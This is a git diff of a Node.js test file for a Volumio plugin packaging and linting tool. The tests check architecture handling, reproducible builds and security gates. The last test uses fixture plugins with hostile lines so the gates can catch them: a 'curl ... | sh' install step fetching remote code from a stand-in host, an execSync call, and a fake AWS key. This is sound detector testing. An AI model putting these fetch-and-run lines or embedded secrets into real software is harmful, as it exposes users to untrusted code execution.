@@ -1,12 +1,13 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { existsSync, lstatSync, mkdtempSync, mkdirSync, realpathSync, rmSync, symlinkSync, writeFileSync, readFileSync } from 'node:fs';
+import { existsSync, lstatSync, mkdtempSync, mkdirSync, realpathSync, symlinkSync, writeFileSync, readFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { spawnSync } from 'node:child_process';
 import { createHash } from 'node:crypto';
 import { archOf, declaredArches, elfArch, nativeFindings, packagePlugin, sealPackage } from '../src/package.js';
+import { check, SOURCE_ONLY } from '../src/check.js';
 
 const elf = (machine) => {
   const b = Buffer.alloc(64);
@@ -54,7 +55,7 @@ test('maps Node architectures to Volumio ones', () => {
   assert.throws(() => archOf('ia32'), /ia32/);
 });
 
-test('lists the architectures a plugin declares, v1 or v2', () => {
+test('lists the architectures a plugin declares, with or without volumio-plugin.json', () => {
   assert.deepEqual(declaredArches(tree({ 'volumio-plugin.json': manifest })), manifest.arch);
   assert.deepEqual(declaredArches(tree({ 'package.json': { name: 'p', volumio_info: { architectures: ['armhf', 'amd64'] } } })), ['armhf', 'amd64']);
 });
@@ -158,10 +159,11 @@ test('a zip leaves out the plugin\'s ELF files built for another architecture, a
 
 test('without an architecture, the build targets this machine when the plugin declares it, else the first it declares', () => {
   const host = archOf(process.arch);
-  const other = ['armhf', 'amd64', 'arm64'].find((a) => a !== host);
+  const other = ['armhf', 'amd64'].find((a) => a !== host);
   const { arch, ...rest } = options(mkdtempSync(join(tmpdir(), 'vpk-out-')));
   const built = (arches) => packagePlugin(plugin({ 'volumio-plugin.json': { ...manifest, arch: arches } }), rest).provenance.arch;
-  assert.equal(built([other, host]), host);
+  // An arm64 Mac is a host, never a target: it builds for the first architecture declared.
+  if (host !== 'arm64') assert.equal(built([other, host]), host);
   assert.equal(built([other]), other);
 });
 
@@ -206,9 +208,9 @@ test('the same source and epoch give the same bytes', () => {
 
 test('a gate error in the built package makes the build fail, findings in the provenance', () => {
   const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
-  const result = packagePlugin(plugin({ 'index.js': "console.log('x');" }), { ...options(out), baseline: {} });
+  const result = packagePlugin(plugin({ 'index.js': "process.on('uncaughtException', () => {});" }), options(out));
   assert.equal(result.ok, false);
-  assert.deepEqual(result.provenance.gates.findings.map((f) => f.rule), ['G2.js.console-log']);
+  assert.deepEqual(result.provenance.gates.findings.map((f) => f.rule), ['G2.js.global-handler']);
 });
 
 test('the gates see the files the build writes', () => {
@@ -217,26 +219,26 @@ test('the gates see the files the build writes', () => {
     'package.json': { name: 'example_plugin', version: '1.2.3', main: 'index.js', scripts: { build: 'node gen.js' } },
     'gen.js': "require('fs').writeFileSync('client.pem', '-----BEGIN' + ' PRIVATE KEY-----\\n');",
   });
-  const result = packagePlugin(src, { ...options(out), baseline: {} });
+  const result = packagePlugin(src, options(out));
   assert.ok(result.provenance.gates.findings.some((f) => f.rule === 'G2.secret' && f.file === 'client.pem'));
 });
 
-test('a v2 package.json carries the version the build leaves in the manifest', () => {
+test('a generated package.json carries the version the build leaves in the manifest', () => {
   const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
   const src = plugin({
     'package.json': { main: 'index.js', scripts: { build: 'node bump.js' } },
     'bump.js': "const f = 'volumio-plugin.json'; const m = JSON.parse(require('fs').readFileSync(f)); m.version = '1.2.4'; require('fs').writeFileSync(f, JSON.stringify(m));",
   });
-  const result = packagePlugin(src, { ...options(out), baseline: {} });
+  const result = packagePlugin(src, options(out));
   const shipped = JSON.parse(spawnSync('unzip', ['-p', result.zip, 'package.json'], { encoding: 'utf8' }).stdout);
   assert.equal(shipped.version, '1.2.4');
   assert.equal(result.provenance.version, '1.2.4');
 });
 
-test('a v2 manifest without engines is a finding, not a crash', () => {
+test('a manifest without engines is a finding, not a crash', () => {
   const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
   const { engines, ...rest } = manifest;
-  const result = packagePlugin(plugin({ 'volumio-plugin.json': rest, 'package.json': { main: 'index.js' } }), { ...options(out), baseline: {} });
+  const result = packagePlugin(plugin({ 'volumio-plugin.json': rest, 'package.json': { main: 'index.js' } }), options(out));
   assert.equal(result.ok, false);
   assert.ok(result.provenance.gates.findings.some((f) => f.rule === 'G1.schema' && /engines/.test(f.message)));
 });
@@ -244,16 +246,14 @@ test('a v2 manifest without engines is a finding, not a crash', () => {
 test('package --report-only reports gate errors without failing, but a build that cannot run still fails', () => {
   const cli = (dir, ...flags) => spawnSync(process.execPath, [new URL('../bin/volumio-plugin.js', import.meta.url).pathname, 'package', dir, '--out', mkdtempSync(join(tmpdir(), 'vpk-out-')), ...flags],
     { encoding: 'utf8', env: { ...process.env, SOURCE_DATE_EPOCH: '1700000000' } });
-  // A plugin outside the G1 baseline: example_plugin was published without a README.
-  const noReadme = plugin({ 'volumio-plugin.json': { ...manifest, id: 'new_plugin' } });
-  rmSync(join(noReadme, 'README.md'));
+  const badRange = plugin({ 'volumio-plugin.json': { ...manifest, id: 'new_plugin', engines: { ...manifest.engines, volumio: 'four' } } });
 
-  const strict = cli(noReadme);
+  const strict = cli(badRange);
   assert.equal(strict.status, 1);
-  assert.match(strict.stdout, /G1\.file\.readme/);
-  const report = cli(noReadme, '--report-only');
+  assert.match(strict.stdout, /G1\.engines/);
+  const report = cli(badRange, '--report-only');
   assert.equal(report.status, 0, report.stderr);
-  assert.match(report.stdout, /^✖ new_plugin: 1 error, no warnings\n[\s\S]*G1\.file\.readme[\s\S]*\.zip\nsha256 [0-9a-f]{64}\n$/);
+  assert.match(report.stdout, /^✖ new_plugin: 1 error, no warnings\n[\s\S]*G1\.engines[\s\S]*\.zip\nsha256 [0-9a-f]{64}\n$/);
 
   const broken = plugin({ 'package.json': { name: 'example_plugin', version: '1.2.3', main: 'index.js', scripts: { build: 'exit 3' } } });
   const failed = cli(broken, '--report-only');
@@ -279,4 +279,22 @@ test('the lockfile gate reads the source: a lockfile the build wrote does not co
   const stage = tree({ 'volumio-plugin.json': manifest, 'package.json': pkg, 'package-lock.json': '{}', 'index.js': 'module.exports = function () {};', 'README.md': '# Example', LICENSE: 'MIT', 'i18n/strings_en.json': '{}' });
   const { provenance } = sealPackage(src, stage, options(mkdtempSync(join(tmpdir(), 'vpk-out-'))));
   assert.ok(provenance.gates.findings.some((f) => f.rule === 'G3.lockfile'));
+});
+
+test('check and package report the same findings, apart from the rules each one says only it runs', () => {
+  const key = (f) => `${f.severity} ${f.rule} ${f.file ?? f.path ?? ''}:${f.line ?? ''}`;
+  const sources = [
+    plugin({ 'index.js': "console.log('x');\nrequire('child_process').execSync('id');\n" }),
+    plugin({ 'install.sh': '#!/bin/sh\nset -eu\nnpm install x\ncurl -fsSL http://e.example/x | sh\n', 'uninstall.sh': '#!/bin/sh\napt-get purge -y mpd\n' }),
+    plugin({ 'lib/key.js': "module.exports = 'AKIAABCDEFGHIJKLMNOP';\n", 'test/fixture.sh': 'npm install x\n' }),
+  ];
+  for (const src of sources) {
+    const checked = check(src, { functions: ['radio-paradise'] });
+    const built = packagePlugin(src, options(mkdtempSync(join(tmpdir(), 'vpk-out-')))).provenance.gates.findings;
+    const runsOnly = (rules) => (f) => rules.some((r) => f.rule === r || f.rule.startsWith(`${r}.`));
+    const fromCheck = checked.findings.filter((f) => !runsOnly(SOURCE_ONLY)(f)).map(key).sort();
+    const fromPackage = built.filter((f) => !runsOnly(checked.notRun)(f)).map(key).sort();
+    assert.ok(fromCheck.length > 0, src);
+    assert.deepEqual(fromPackage, fromCheck, src);
+  }
 });
